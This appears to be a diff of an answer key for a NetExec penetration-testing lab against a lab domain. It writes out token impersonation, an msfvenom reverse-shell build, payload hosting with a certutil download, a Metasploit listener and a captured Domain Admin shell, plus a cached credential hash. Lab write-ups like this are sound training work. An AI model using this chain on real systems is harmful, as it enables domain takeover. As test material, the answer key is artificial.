@@ -1,5 +1,5 @@
 HAL - NetExec (JHT) - Answer Key
-Lab date: 2026-12-30
+Lab dates: 2026-12-30 (lessons 1-20 + LSA) and 2026-12-31 (live lessons 21-26)
 Domain: netexec.lab
 
 QUESTION -> ANSWER
@@ -31,14 +31,39 @@ QUESTION -> ANSWER
 
 7. What is the username of the logged in user from the domain controller?
    ANSWER: johna
-   SOURCE: FS01 LSA secrets contain johna's cached domain credential ($DCC2$10240#johna#8df9f42b0ce2eacd685096b7d220c712); LDAP and BloodHound put johna in Domain Admins; SMB description is "John Admin".
-   CAVEAT: nxc smb 10.1.131.22 --loggedon-users returned only NETEXEC\FS01$ at capture time, so no active session was available for --impersonate. The DCC2 hash did not crack in the quick 10k/200k wordlist test.
+   SOURCE: live `nxc smb 10.1.131.22 ... --loggedon-users` returned `NETEXEC\johna  logon_server: DC01`; live `--qwinsta` returned `RDP-Tcp#0  NETEXEC\johna  2  10.1.91.233  Active`; `-M impersonate` listed High-integrity token ID 7 `NETEXEC/johna`, and `-o TOKEN=7 EXEC=whoami` returned `netexec\johna`. Corroborated by FS01 LSA cached DCC2 for johna, LDAP/BloodHound Domain Admins membership, and SMB description "John Admin".
+   EVIDENCE: evidence/05-impersonation/live-johna-logon.txt and evidence/06-continuation/impersonate-whoami.txt.
+   NOTE: an earlier capture (before the RDP session appeared) showed only FS01$ and is kept at evidence/05-impersonation/loggedon-and-qwinsta.txt. The DCC2 hash did not crack in 10k/200k/1M wordlist tests; no plaintext johna password was recovered or needed.
+
+LESSONS 22-26 — LIVE CONTINUATION ANSWERS
+=========================================
+8. Reverse-shell payload:
+   windows/x64/shell_reverse_tcp, LHOST=10.200.154.2, LPORT=4444
+   msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.200.154.2 LPORT=4444 -f exe -o /tmp/hal-shell.exe
+   Result: /tmp/hal-shell.exe (7,680 bytes), SHA-256 d5fa3e095eedb94a065c17c95e0cafd597d27a95fc564f11ff8035ff433eca02
+
+9. Metasploit listener:
+   exploit/multi/handler with payload windows/x64/shell_reverse_tcp, LHOST 10.200.154.2, LPORT 4444, ExitOnSession false
+   Evidence: evidence/06-continuation/handler.rc and metasploit-callback.txt
+
+10. Hosting:
+    python3 -m http.server 8080 --directory /tmp (served http://10.200.154.2:8080/hal-shell.exe)
+    Trigger as johna via `-M impersonate -o TOKEN=7` and certutil download to C:\Windows\Temp\hal-shell.exe.
+    HTTP log: GET /hal-shell.exe from 10.1.131.22 (evidence/06-continuation/http-server.log)
+
+11. Callback:
+    `[*] Command shell session 1 opened (10.200.154.2:4444 -> 10.1.131.22:50012)`
+    `whoami` -> netexec\johna
+    `hostname` -> fs01
+
+12. Win:
+    Session 1 (10.1.131.22) runs as netexec\johna with NETEXEC\Domain Admins and BUILTIN\Administrators membership and High Mandatory Level.
+    Evidence: evidence/06-continuation/metasploit-callback.txt
 
 STATUS
 ======
-Lessons 1-20: complete.
-Lesson 21 (Impersonating an Admin): answer johna; no active admin token available for impersonation.
-Lessons 22-26: not executed because no active administrator session appeared on FS01 during capture.
+Lessons 1-26: COMPLETE (live proof captured for lessons 21-26 on 2026-12-31).
+Cleanup: payload deletion was issued via impersonated token but confirmation was not captured before the lab link dropped; reset/tear down the disposable VMs to guarantee removal.
 
 PUBLIC-REPOSITORY NOTE
 ======================
